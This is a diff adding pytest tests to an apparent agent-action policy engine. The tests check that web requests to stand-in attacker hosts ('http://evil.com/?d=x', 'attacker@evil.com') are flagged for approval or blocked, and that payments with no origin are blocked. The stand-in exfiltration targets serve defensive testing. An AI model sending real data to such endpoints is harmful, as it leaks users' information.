@@ -94,3 +94,39 @@ def test_reasons_never_empty_for_block_or_approval():
     d2 = decide(ActionRequest(id="a2", tool="send_payment", params={"amount": 1}, origin_ids=["u1"]), False, 45, policy)
     assert d2.outcome in ("require_approval", "block")
     assert d2.reasons
+
+
+def test_web_request_arbitrary_endpoint_key_and_nested_domains():
+    policy = load_policy(Path("policy.yaml"))
+    action = ActionRequest(
+        id="w1",
+        tool="web_request",
+        params={"endpoint": "http://evil.com/?d=x"},
+        origin_ids=["u1"],
+    )
+    risk = score_action(action, False, policy, user_task="fetch web endpoint")
+    assert risk >= 45
+    decision = decide(action, False, risk, policy)
+    assert decision.outcome in ("require_approval", "block")
+
+    nested = ActionRequest(
+        id="w2",
+        tool="web_request",
+        params={"targets": [{"custom": "attacker@evil.com"}]},
+        origin_ids=["u1"],
+    )
+    nested_risk = score_action(nested, False, policy, user_task="web request")
+    assert nested_risk >= 45
+
+
+def test_empty_origin_ids_treated_as_tainted_for_privileged_tools():
+    policy = load_policy(Path("policy.yaml"))
+    action = ActionRequest(
+        id="p1",
+        tool="send_payment",
+        params={"amount": 10, "to": "billing@company.com"},
+        origin_ids=[],
+    )
+    risk = score_action(action, False, policy, user_task="send payment")
+    decision = decide(action, False, risk, policy)
+    assert decision.outcome == "block"
